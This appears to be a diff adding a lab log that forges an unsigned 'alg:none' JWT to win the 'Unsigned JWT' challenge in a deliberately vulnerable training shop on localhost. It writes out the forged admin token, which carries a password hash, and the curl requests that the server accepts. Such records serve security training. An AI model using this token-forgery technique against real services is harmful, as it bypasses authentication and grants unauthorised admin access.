@@ -1,0 +1,23 @@
+# A08 Software/Data Integrity Failures  --  forge UNSIGNED (alg:none) JWT  (tools: python3 + base64 + curl)
+#    jwt_tool is incompatible with this box's Python 3.14, so the token is forged with base64/curl.
+
+$ HEADER='{"typ":"JWT","alg":"none"}'  |  base64url            # algorithm downgraded to none
+$ PAYLOAD=<original token payload, email swapped to jwtn3d@juice-sh.op>
+$ FORGED="$HEADER.$PAYLOAD."                                       # trailing dot = EMPTY signature
+
+forged token:
+  eyJ0eXAiOiAiSldUIiwgImFsZyI6ICJub25lIn0.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiand0
+  bjNkQGp1aWNlLXNoLm9wIiwicGFzc3dvcmQiOiIwMTkyMDIzYTdiYmQ3MzI1MDUxNmYwNjlkZjE4YjUwMCIsInJvbGUiOiJh
+  ZG1pbiIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIiLCJwcm9maWxlSW1hZ2UiOiJhc3NldHMvcHVibGljL2lt
+  YWdlcy91cGxvYWRzL2RlZmF1bHRBZG1pbi5wbmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRB
+  dCI6IjIwMjYtMTItMjcgMDg6MzM6MTUuNzQ3ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjcgMDg6MzM6MTUuNzQ3
+  ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6MSwiaWF0IjoxNzk4MzYyNjA0fQ.
+
+decoded header -> {"typ": "JWT", "alg": "none"}
+
+$ curl http://localhost:3000/rest/user/whoami -H "Authorization: Bearer $FORGED"
+{"user":{}}
+-> HTTP 200
+
+$ curl http://localhost:3000/api/Challenges  (confirm challenge status)
+   => challenge 'Unsigned JWT'  SOLVED = True
